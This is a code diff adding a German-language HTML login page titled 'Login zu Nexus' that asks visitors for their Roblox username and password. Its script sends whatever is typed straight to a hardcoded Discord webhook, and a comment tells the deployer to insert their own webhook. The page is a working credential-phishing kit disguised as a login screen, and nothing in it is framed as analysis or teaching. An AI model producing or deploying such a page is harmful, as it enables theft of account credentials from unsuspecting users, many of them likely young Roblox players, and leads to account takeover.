@@ -1,0 +1,145 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="UTF-8">
+<title>Login zu Nexus</title>
+<style>
+    body {
+        font-family: "Poppins", sans-serif;
+        background: url('https://www.agentur-eulenblick.de/fileadmin/bilder/Blog/code_beispiel_aus_texteditor.jpg') no-repeat center center fixed;
+        background-size: cover;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        margin: 0;
+        color: #fff;
+    }
+
+    .container {
+        background: rgba(0, 0, 0, 0.45);
+        border-radius: 15px;
+        padding: 30px;
+        width: 380px;
+        box-shadow: 0 8px 20px rgba(0,0,0,0.6);
+        backdrop-filter: blur(8px);
+        text-align: center;
+    }
+
+    h2 {
+        margin-bottom: 25px;
+        font-weight: 500;
+        letter-spacing: 1px;
+    }
+
+    .input-group {
+        margin-bottom: 20px;
+        text-align: left;
+    }
+
+    label {
+        display: block;
+        margin-bottom: 6px;
+        font-size: 14px;
+        opacity: 0.85;
+    }
+
+    input[type="text"] {
+        width: 100%;
+        padding: 12px 15px;
+        border-radius: 10px;
+        border: none;
+        font-size: 15px;
+        background: rgba(255,255,255,0.15);
+        color: #fff;
+        outline: none;
+        transition: 0.2s;
+    }
+
+    input[type="text"]:focus {
+        background: rgba(255,255,255,0.25);
+        box-shadow: 0 0 0 2px rgba(255,255,255,0.4);
+    }
+
+    button {
+        width: 100%;
+        padding: 12px;
+        border: none;
+        border-radius: 10px;
+        background: #4f7cff;
+        color: white;
+        font-size: 16px;
+        cursor: pointer;
+        transition: 0.2s;
+        margin-top: 10px;
+    }
+
+    button:hover {
+        background: #6f92ff;
+    }
+
+    .status {
+        margin-top: 15px;
+        font-size: 14px;
+        opacity: 0.9;
+        min-height: 20px;
+    }
+</style>
+</head>
+<body>
+
+<div class="container">
+    <h2>📩 Bitte Roblox Daten Benutzen</h2>
+
+    <div class="input-group">
+        <label for="text1">Benutzername</label>
+        <input type="text" id="text1" placeholder="Gib etwas ein...">
+    </div>
+
+    <div class="input-group">
+        <label for="text2">Passwort</label>
+        <input type="text" id="text2" placeholder="Noch ein Text...">
+    </div>
+
+    <button id="sendBtn">Login</button>
+    <div class="status" id="statusBox"></div>
+</div>
+
+<script>
+const webhookURL = "https://discord.com/api/webhooks/1445453891163652249/EoRj7sdLstsKY3-hxXNbefBzF854_nnCnWu3GbZq0cNoIAJCtPQtuI77Hqo2VvPuCfPG"; // hier deinen eigenen Webhook einsetzen
+
+document.getElementById("sendBtn").addEventListener("click", async () => {
+    const text1 = document.getElementById("text1").value.trim();
+    const text2 = document.getElementById("text2").value.trim();
+
+    if (!text1 && !text2) {
+        document.getElementById("statusBox").textContent = "❗ Bitte etwas eingeben.";
+        document.getElementById("statusBox").style.color = "#ff9999";
+        return;
+    }
+
+    const payload = {
+        content: `📩 **Eingaben:**\n➡️ Text 1: ${text1 || "—"}\n➡️ Text 2: ${text2 || "—"}`
+    };
+
+    const res = await fetch(webhookURL, {
+        method: "POST",
+        headers: {"Content-Type": "application/json"},
+        body: JSON.stringify(payload)
+    });
+
+    const statusBox = document.getElementById("statusBox");
+    if (res.ok) {
+        statusBox.textContent = "✔️ Erfolgreich gesendet!";
+        statusBox.style.color = "#90ee90";
+        document.getElementById("text1").value = "";
+        document.getElementById("text2").value = "";
+    } else {
+        statusBox.textContent = "❌ Fehler beim Senden.";
+        statusBox.style.color = "#ff7777";
+    }
+});
+</script>
+
+</body>
+</html>
